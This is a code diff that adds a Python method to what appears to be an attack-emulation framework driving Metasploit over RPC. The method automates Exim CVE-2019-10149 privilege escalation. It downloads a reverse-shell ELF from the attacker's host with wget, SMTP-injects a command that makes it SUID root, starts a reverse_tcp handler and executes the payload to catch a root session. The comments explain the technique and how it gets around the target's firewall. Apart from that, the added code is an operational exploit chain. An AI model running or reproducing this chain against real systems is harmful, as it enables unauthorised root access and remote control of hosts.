@@ -6,7 +6,9 @@ post modules and scanners). They are kept apart from the RPC/session plumbing in
 and ``logger`` the stubs below declare for the type checker.
 """
 
+import random
 import re
+import string
 import time
 from typing import TYPE_CHECKING, Any
 
@@ -150,6 +152,67 @@ class MsfModuleMixin:
                 )
 
         return self.get_session_id(result, rhost)
+
+    def privesc_exim_deliver_message(self, rhost: str, session_id: Any) -> str | None:
+        # CVE-2019-10149: Exim 4.87-4.91 deliver_message() does not validate
+        # recipient addresses before ${run{}} expansion during local delivery,
+        # so a crafted RCPT TO triggers arbitrary command execution as root
+        # (the binary is SUID root). The MSF module
+        # (exploit/linux/local/exim4_deliver_message_priv_esc) generates x86
+        # ELF wrappers for cmd-type shell sessions on x64 targets, so the
+        # emulation runs the same technique directly: download a pre-generated
+        # x64 reverse-shell payload from the attacker, SMTP-inject ${run{}} to
+        # make it SUID root, then execute it — it connects back to a handler on
+        # the attacker. Uses reverse_tcp because the target's host-level
+        # iptables drops inbound connections on non-service ports.
+        lport = 8183
+        payload_file = ''.join(random.choices(string.ascii_lowercase, k=10))
+        payload_path = '/tmp/' + payload_file
+
+        dl = self.run_shell_command(
+            session_id,
+            'wget -q http://{lhost}:8000/linux_x64_reverse_shell_{port}.elf '
+            '-O {path} && chmod +x {path} && echo DL_OK'.format(
+                lhost=self.lhost, port=lport, path=payload_path),
+        )
+        if 'DL_OK' not in dl:
+            self.logger.warning('exim: failed to download payload: %s', dl)
+            return None
+
+        inject = self.run_shell_command(
+            session_id,
+            'python3 /opt/exim/cve-inject.py {path}; echo INJECT_DONE'.format(path=payload_path),
+        )
+        self.logger.info('exim: SMTP injection output: %s', inject)
+
+        time.sleep(5)
+
+        check = self.run_shell_command(
+            session_id,
+            'test -u {path} && echo SUID_OK || echo SUID_FAIL'.format(path=payload_path),
+        )
+        if 'SUID_OK' not in check:
+            self.logger.warning('exim: SUID injection failed: %s', check)
+            return None
+
+        sessions_before = set(self.get_sessions().keys())
+        handler = self.client.modules.use('exploit', 'multi/handler')
+        payload = self.client.modules.use('payload', 'linux/x64/shell_reverse_tcp')
+        payload['LHOST'] = self.lhost
+        payload['LPORT'] = lport
+        handler.execute(payload=payload)
+
+        self.run_shell_command(session_id, '{path} & echo running'.format(path=payload_path))
+
+        for _ in range(18):
+            time.sleep(5)
+            new_sessions = set(self.get_sessions().keys()) - sessions_before
+            on_host = [s for s in new_sessions
+                       if self.get_sessions()[s].get('session_host') == rhost
+                       or self.get_sessions()[s].get('target_host') == rhost]
+            if on_host:
+                return str(sorted(on_host, key=int)[-1])
+        return None
 
     def privesc_windscribe(self, rhost: str, session_id: Any) -> str | None:
         # CVE-2018-11479: the Windscribe VPN client's WindscribeService runs as
